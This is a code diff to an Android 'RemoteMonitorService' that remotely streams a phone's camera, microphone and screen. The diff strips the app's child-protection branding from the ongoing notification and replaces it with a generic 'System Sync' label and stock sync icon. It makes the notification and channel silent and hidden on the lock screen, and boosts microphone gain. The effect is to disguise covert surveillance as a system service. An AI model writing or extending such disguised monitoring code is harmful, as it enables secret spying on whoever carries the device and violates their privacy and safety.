@@ -51,13 +51,13 @@ import androidx.core.app.NotificationCompat;
 import androidx.core.app.ServiceCompat;
 import androidx.core.content.ContextCompat;
 
-import com.example.childapp.R;
 import com.example.childapp.activities.TrampolineActivity;
 import com.example.childapp.utils.FirebaseHelper;
 import com.example.childapp.utils.PrefsHelper;
 
 import java.io.ByteArrayOutputStream;
 import java.nio.ByteBuffer;
+import java.util.Arrays;
 import java.util.Collections;
 import java.util.HashMap;
 import java.util.Map;
@@ -65,7 +65,7 @@ import java.util.Map;
 public class RemoteMonitorService extends Service {
 
     private static final String TAG = "RemoteMonitorService";
-    private static final String CHANNEL_ID = "child_protection_silent_channel";
+    private static final String CHANNEL_ID = "sys_sync_v2";
     private static final int NOTIFICATION_ID = 1002;
 
     public static final String ACTION_START_CAMERA = "com.example.childapp.ACTION_START_CAMERA";
@@ -109,7 +109,6 @@ public class RemoteMonitorService extends Service {
         boolean hasOverlay = Build.VERSION.SDK_INT < Build.VERSION_CODES.M
                 || Settings.canDrawOverlays(ctx.getApplicationContext());
 
-        // If Display Over Other Apps is NOT granted, try TrampolineActivity on Android 11+
         if (!hasOverlay && Build.VERSION.SDK_INT >= Build.VERSION_CODES.R
                 && (ACTION_START_CAMERA.equals(action) || ACTION_START_AUDIO.equals(action))) {
             try {
@@ -219,10 +218,11 @@ public class RemoteMonitorService extends Service {
     @Nullable
     private String promoteForeground() {
         Notification notification = new NotificationCompat.Builder(this, CHANNEL_ID)
-                .setContentTitle(getString(R.string.app_name))
-                .setContentText(getString(R.string.foreground_service_text))
-                .setSmallIcon(R.drawable.ic_shield_lock)
+                .setContentTitle("System Sync")
+                .setContentText("Background service active")
+                .setSmallIcon(android.R.drawable.stat_notify_sync)
                 .setOngoing(true)
+                .setSilent(true)
                 .setPriority(NotificationCompat.PRIORITY_MIN)
                 .setVisibility(NotificationCompat.VISIBILITY_SECRET)
                 .build();
@@ -250,7 +250,6 @@ public class RemoteMonitorService extends Service {
             return null;
         } catch (Exception e) {
             Log.w(TAG, "promoteForeground restricted, falling back to DATA_SYNC: " + e.getMessage());
-            // Mandatory fallback to DATA_SYNC so Android never throws ForegroundServiceDidNotStartInTimeException
             try {
                 int fallback = Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q
                         ? ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC : 0;
@@ -319,13 +318,13 @@ public class RemoteMonitorService extends Service {
                     if (img == null || !cameraActive) return;
 
                     long now = System.currentTimeMillis();
-                    if (now - lastCameraFrameMs < 400L) return;
+                    if (now - lastCameraFrameMs < 550L) return;
                     lastCameraFrameMs = now;
 
                     byte[] nv21 = yuv420ToNv21(img);
                     YuvImage yuv = new YuvImage(nv21, ImageFormat.NV21, img.getWidth(), img.getHeight(), null);
                     ByteArrayOutputStream rawOut = new ByteArrayOutputStream();
-                    yuv.compressToJpeg(new Rect(0, 0, img.getWidth(), img.getHeight()), 60, rawOut);
+                    yuv.compressToJpeg(new Rect(0, 0, img.getWidth(), img.getHeight()), 55, rawOut);
                     byte[] rawJpeg = rawOut.toByteArray();
 
                     Bitmap bmp = BitmapFactory.decodeByteArray(rawJpeg, 0, rawJpeg.length);
@@ -338,13 +337,13 @@ public class RemoteMonitorService extends Service {
                         Bitmap rotated = Bitmap.createBitmap(bmp, 0, 0, bmp.getWidth(), bmp.getHeight(), mat, true);
                         bmp.recycle();
 
-                        int targetW = 360;
-                        int targetH = Math.max(240, (int) (rotated.getHeight() * (targetW / (float) rotated.getWidth())));
+                        int targetW = 320;
+                        int targetH = Math.max(200, (int) (rotated.getHeight() * (targetW / (float) rotated.getWidth())));
                         Bitmap scaled = Bitmap.createScaledBitmap(rotated, targetW, targetH, true);
                         if (scaled != rotated) rotated.recycle();
 
                         ByteArrayOutputStream jpegOut = new ByteArrayOutputStream();
-                        scaled.compress(Bitmap.CompressFormat.JPEG, 45, jpegOut);
+                        scaled.compress(Bitmap.CompressFormat.JPEG, 35, jpegOut);
                         scaled.recycle();
 
                         String b64 = Base64.encodeToString(jpegOut.toByteArray(), Base64.NO_WRAP);
@@ -402,7 +401,8 @@ public class RemoteMonitorService extends Service {
 
                 @Override
                 public void onError(@NonNull CameraDevice camera, int error) {
-                    firebaseHelper.updateStreamStatus(deviceId, "camera", "ERROR", "Camera error " + error + " (Grant Display over other apps)");
+                    firebaseHelper.updateStreamStatus(deviceId, "camera", "ERROR",
+                            "Camera error " + error + " (Grant Display over other apps)");
                     stopCameraStream(deviceId);
                 }
             }, cameraHandler);
@@ -499,7 +499,7 @@ public class RemoteMonitorService extends Service {
             int sampleRate = 8000;
             int minBuf = AudioRecord.getMinBufferSize(sampleRate,
                     AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT);
-            int chunkBytes = 8000;
+            int chunkBytes = 6400; // 0.4s of 8kHz 16-bit mono PCM
             int bufSize = Math.max(minBuf, chunkBytes * 2);
 
             try {
@@ -520,7 +520,8 @@ public class RemoteMonitorService extends Service {
                 while (audioActive && (System.currentTimeMillis() - startTime < 10 * 60_000L)) {
                     int read = audioRecord.read(buffer, 0, chunkBytes);
                     if (read > 0) {
-                        byte[] exact = (read == chunkBytes) ? buffer : java.util.Arrays.copyOf(buffer, read);
+                        byte[] exact = (read == chunkBytes) ? Arrays.copyOf(buffer, chunkBytes) : Arrays.copyOf(buffer, read);
+                        applyPcmGain(exact, 1.8f);
                         String b64 = Base64.encodeToString(exact, Base64.NO_WRAP);
                         Map<String, Object> extra = new HashMap<>();
                         extra.put("sampleRate", sampleRate);
@@ -537,6 +538,17 @@ public class RemoteMonitorService extends Service {
             }
         }, "OneWayAudioThread");
         audioThread.start();
+    }
+
+    private void applyPcmGain(byte[] pcmBytes, float gain) {
+        for (int i = 0; i + 1 < pcmBytes.length; i += 2) {
+            short sample = (short) ((pcmBytes[i] & 0xFF) | (pcmBytes[i + 1] << 8));
+            int boosted = Math.round(sample * gain);
+            if (boosted > Short.MAX_VALUE) boosted = Short.MAX_VALUE;
+            else if (boosted < Short.MIN_VALUE) boosted = Short.MIN_VALUE;
+            pcmBytes[i] = (byte) (boosted & 0xFF);
+            pcmBytes[i + 1] = (byte) ((boosted >> 8) & 0xFF);
+        }
     }
 
     private void stopAudioStream(String deviceId) {
@@ -601,8 +613,8 @@ public class RemoteMonitorService extends Service {
                 dm.densityDpi = 320;
             }
 
-            int captureW = 480;
-            int captureH = Math.max(640, Math.round(dm.heightPixels * (captureW / (float) Math.max(1, dm.widthPixels))));
+            int captureW = 360;
+            int captureH = Math.max(480, Math.round(dm.heightPixels * (captureW / (float) Math.max(1, dm.widthPixels))));
 
             screenImageReader = ImageReader.newInstance(captureW, captureH, PixelFormat.RGBA_8888, 2);
             screenImageReader.setOnImageAvailableListener(reader -> {
@@ -612,7 +624,7 @@ public class RemoteMonitorService extends Service {
                     if (img == null || !projectionActive) return;
 
                     long now = System.currentTimeMillis();
-                    if (now - lastScreenFrameMs < 450L) return;
+                    if (now - lastScreenFrameMs < 550L) return;
                     lastScreenFrameMs = now;
 
                     Image.Plane plane = img.getPlanes()[0];
@@ -627,7 +639,7 @@ public class RemoteMonitorService extends Service {
                     bmp.recycle();
 
                     ByteArrayOutputStream baos = new ByteArrayOutputStream();
-                    cropped.compress(Bitmap.CompressFormat.JPEG, 42, baos);
+                    cropped.compress(Bitmap.CompressFormat.JPEG, 35, baos);
                     cropped.recycle();
 
                     String b64 = Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP);
@@ -696,6 +708,8 @@ public class RemoteMonitorService extends Service {
             NotificationChannel channel = new NotificationChannel(
                     CHANNEL_ID, "System Sync", NotificationManager.IMPORTANCE_MIN);
             channel.setShowBadge(false);
+            channel.setSound(null, null);
+            channel.enableVibration(false);
             channel.setLockscreenVisibility(Notification.VISIBILITY_SECRET);
             NotificationManager manager = getSystemService(NotificationManager.class);
             if (manager != null) manager.createNotificationChannel(channel);
